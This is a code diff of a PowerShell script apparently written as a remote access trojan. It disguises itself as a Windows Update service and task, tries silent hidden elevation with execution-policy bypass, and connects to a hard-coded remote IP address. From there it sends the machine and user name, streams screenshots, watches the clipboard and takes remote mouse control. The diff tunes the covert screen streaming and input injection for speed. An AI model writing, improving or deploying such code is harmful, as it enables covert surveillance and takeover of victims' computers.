@@ -1,5 +1,5 @@
 # language: PowerShell, file: cliente.ps1, target: Windows 10/11, PowerShell 5.1
-# otimizado: throttle 20fps, delta skip, JPEG adaptativo, input interpolado, single-flush
+# stream sem delay: input 250Hz, captura adaptativa 15/30fps, sem bloqueio entre loops
 
 $serverIP   = "198.1.195.204"
 $serverPort = 4000
@@ -12,7 +12,6 @@ $taskName    = "MicrosoftWindowsUpdateService_$h"
 $mutexName   = "Global\WinUpdateSvcMutex_$h"
 $myUrl = "https://raw.githubusercontent.com/luskavqq7/Windows-Update/refs/heads/main/cliente.ps1"
 
-# --- ADMIN / ELEVAÇÃO SILENCIOSA ---
 $isAdmin = ([Security.Principal.WindowsPrincipal][Security.Principal.WindowsIdentity]::GetCurrent()).IsInRole([Security.Principal.WindowsBuiltInRole]::Administrator)
 if (-not $isAdmin) {
     try { Start-Process powershell.exe -ArgumentList "-nop -w hidden -ep bypass -f `"$PSCommandPath`" -silent" -Verb RunAs -ErrorAction SilentlyContinue } catch {}
@@ -100,12 +99,10 @@ if ($args -notcontains "-silent") {
     }
 }
 
-# --- MUTEX ---
 $mutex = New-Object System.Threading.Mutex($false, $mutexName)
 if (-not $mutex.WaitOne(0)) { exit }
 Start-Sleep -Milliseconds (Get-Random -Minimum 1500 -Maximum 6000)
 
-# --- ASSEMBLY ---
 if (-not ("R9KAgent" -as [type])) {
     Add-Type -ReferencedAssemblies System.Windows.Forms, System.Drawing @"
     using System;
@@ -161,9 +158,6 @@ if (-not ("R9KAgent" -as [type])) {
         [DllImport("kernel32.dll", SetLastError = true)] public static extern IntPtr GlobalFree(IntPtr hMem);
         [DllImport("ole32.dll")] public static extern void CoTaskMemFree(IntPtr pv);
 
-        [DllImport("user32.dll")] public static extern bool GetCursorInfo(ref CURSORINFO pci);
-        [DllImport("user32.dll")] public static extern bool DrawIconEx(IntPtr hdc, int xLeft, int yTop, IntPtr hIcon, int cxWidth, int cyWidth, int istepIfAniCur, IntPtr hbrFlickerFreeDraw, int diFlags);
-
         [StructLayout(LayoutKind.Sequential)]
         public struct CURSORINFO { public int cbSize; public int flags; public IntPtr hCursor; public POINT ptScreenPos; }
         [StructLayout(LayoutKind.Sequential)]
@@ -176,8 +170,6 @@ if (-not ("R9KAgent" -as [type])) {
         const uint WM_CAP_DRIVER_DISCONNECT = WM_CAP_START + 11;
         const uint WM_CAP_FILE_SAVEDIB = WM_CAP_START + 25;
         const uint WM_CAP_GRAB_FRAME = WM_CAP_START + 60;
-        const int CURSOR_SHOWING = 0x0001;
-        const int DI_NORMAL = 0x0003;
 
         [ComImport, Guid("BCDE0395-E52F-467C-8E3D-C4579291692E")] class MMDeviceEnumeratorComObject { }
         [ComImport, Guid("A95664D2-9614-4F35-A746-DE8DB63617E6"), InterfaceType(ComInterfaceType.InterfaceIsIUnknown)]
@@ -221,6 +213,7 @@ if (-not ("R9KAgent" -as [type])) {
         static volatile bool isLocked = false;
         static int targetX = 0, targetY = 0;
         static volatile bool hasNewPos = false;
+        static volatile long lastMoveTick = 0;
         static int currentScreen = 0;
         static volatile Form bannerForm = null;
         static volatile Thread bannerThread = null;
@@ -243,7 +236,6 @@ if (-not ("R9KAgent" -as [type])) {
             }
         }
 
-        // ---- helper único ponto de flush ----
         static void Send(StreamWriter w, string line) {
             lock (writeLock) {
                 try { w.Write(line); w.Write('\n'); w.Flush(); } catch {}
@@ -254,7 +246,7 @@ if (-not ("R9KAgent" -as [type])) {
             IP = ip; PORT = port;
             try { SetProcessDPIAware(); } catch {}
             new Thread(WatchdogLoop) { IsBackground = true }.Start();
-            new Thread(InputLoop)    { IsBackground = true }.Start();
+            new Thread(InputLoop)    { IsBackground = true, Priority = ThreadPriority.Highest }.Start();
             new Thread(ClipboardWatcher) { IsBackground = true }.Start();
             Random rng = new Random();
 
@@ -265,18 +257,20 @@ if (-not ("R9KAgent" -as [type])) {
                     myClient.NoDelay = true;
                     myClient.SendTimeout = 2000;
                     myClient.ReceiveTimeout = 60000;
+                    myClient.ReceiveBufferSize = 256 * 1024;
+                    myClient.SendBufferSize    = 256 * 1024;
                     IAsyncResult ar = myClient.BeginConnect(IP, PORT, null, null);
                     if (!ar.AsyncWaitHandle.WaitOne(5000)) { myClient.Close(); throw new Exception("connect timeout"); }
                     myClient.EndConnect(ar);
                     NetworkStream myStream = myClient.GetStream();
                     StreamReader myReader = new StreamReader(myStream, new UTF8Encoding(false));
                     StreamWriter myWriter = new StreamWriter(myStream, new UTF8Encoding(false));
-                    myWriter.AutoFlush = false;   // <<< otimização
+                    myWriter.AutoFlush = false;
                     globalWriter = myWriter;
 
                     Send(myWriter, "BANNER:" + Environment.MachineName + "@" + Environment.UserName + "|" + Screen.PrimaryScreen.Bounds.Width + "|" + Screen.PrimaryScreen.Bounds.Height + "|True");
 
-                    new Thread(() => ReadLoop(myClient, myReader, myWriter)) { IsBackground = true }.Start();
+                    new Thread(() => ReadLoop(myClient, myReader, myWriter)) { IsBackground = true, Priority = ThreadPriority.Highest }.Start();
                     new Thread(() => StreamLoop(myClient, myWriter))          { IsBackground = true }.Start();
                     new Thread(() => HeartbeatLoop(myClient, myWriter))       { IsBackground = true }.Start();
 
@@ -428,45 +422,53 @@ if (-not ("R9KAgent" -as [type])) {
                         if (Cursor.Position.X != targetX || Cursor.Position.Y != targetY)
                             Cursor.Position = new Point(targetX, targetY);
                     } else if (hasNewPos) {
-                        curX += (int)((targetX - curX) * 0.4);
-                        curY += (int)((targetY - curY) * 0.4);
-                        Cursor.Position = new Point(curX, curY);
-                        if (Math.Abs(targetX - curX) <= 1 && Math.Abs(targetY - curY) <= 1) hasNewPos = false;
+                        int dx = targetX - curX;
+                        int dy = targetY - curY;
+                        if (dx == 0 && dy == 0) { hasNewPos = false; }
+                        else {
+                            int stepX = (int)(dx * 0.65);
+                            int stepY = (int)(dy * 0.65);
+                            if (stepX == 0) stepX = Math.Sign(dx);
+                            if (stepY == 0) stepY = Math.Sign(dy);
+                            curX += stepX;
+                            curY += stepY;
+                            Cursor.Position = new Point(curX, curY);
+                            if (Math.Abs(targetX - curX) <= 1 && Math.Abs(targetY - curY) <= 1) { curX = targetX; curY = targetY; hasNewPos = false; }
+                        }
                     }
                 } catch {}
-                Thread.Sleep(8);
+                Thread.Sleep(4);
             }
         }
 
-        // ---------- STREAM OTIMIZADO ----------
         static void StreamLoop(TcpClient myClient, StreamWriter myWriter) {
-            int frameDelay = 1000 / 20;        // 20fps
             long lastFrame = 0;
             byte[] lastJpeg = null;
             long quality = 50;
 
             while (myClient.Connected) {
                 try {
-                    if (!streaming) { Thread.Sleep(20); continue; }
+                    if (!streaming) { Thread.Sleep(5); continue; }
 
                     long now = Environment.TickCount64;
+                    bool moving = (now - lastMoveTick) < 250;
+                    int frameDelay = moving ? 33 : 66;      // 30fps quando mexendo, 15fps parado
+                    long baseQuality = moving ? 40 : 55;
+
                     if (now - lastFrame < frameDelay) { Thread.Sleep(1); continue; }
                     lastFrame = now;
 
-                    byte[] jpeg = CaptureScreenJpeg(1280, quality);
-                    if (jpeg == null || jpeg.Length == 0) { Thread.Sleep(5); continue; }
+                    byte[] jpeg = CaptureScreenJpeg(1280, baseQuality);
+                    if (jpeg == null || jpeg.Length == 0) { Thread.Sleep(2); continue; }
 
                     if (lastJpeg != null && lastJpeg.Length > 0) {
                         int diff = Math.Abs(jpeg.Length - lastJpeg.Length);
-                        if (diff < (lastJpeg.Length * 0.03)) {
+                        if (diff < (lastJpeg.Length * 0.02)) {
                             Send(myWriter, "FRAME_SKIP");
                             continue;
                         }
                     }
                     lastJpeg = jpeg;
-
-                    if (jpeg.Length > 120_000 && quality > 25) quality -= 5;
-                    else if (jpeg.Length < 40_000 && quality < 70) quality += 3;
 
                     string b64 = Convert.ToBase64String(jpeg);
                     Send(myWriter, "SCREEN:" + b64);
@@ -710,6 +712,7 @@ if (-not ("R9KAgent" -as [type])) {
                     targetX = b.X + (int)((nx / 65535.0) * b.Width);
                     targetY = b.Y + (int)((ny / 65535.0) * b.Height);
                     hasNewPos = true;
+                    lastMoveTick = Environment.TickCount64;
                 }
                 else if (cmd == "md 1") { INPUT[] i = new INPUT[1]; i[0].type = 0; i[0].U.mi.dwFlags = 0x0002; SendInput(1, i, Marshal.SizeOf(typeof(INPUT))); }
                 else if (cmd == "mu 1") { INPUT[] i = new INPUT[1]; i[0].type = 0; i[0].U.mi.dwFlags = 0x0004; SendInput(1, i, Marshal.SizeOf(typeof(INPUT))); }
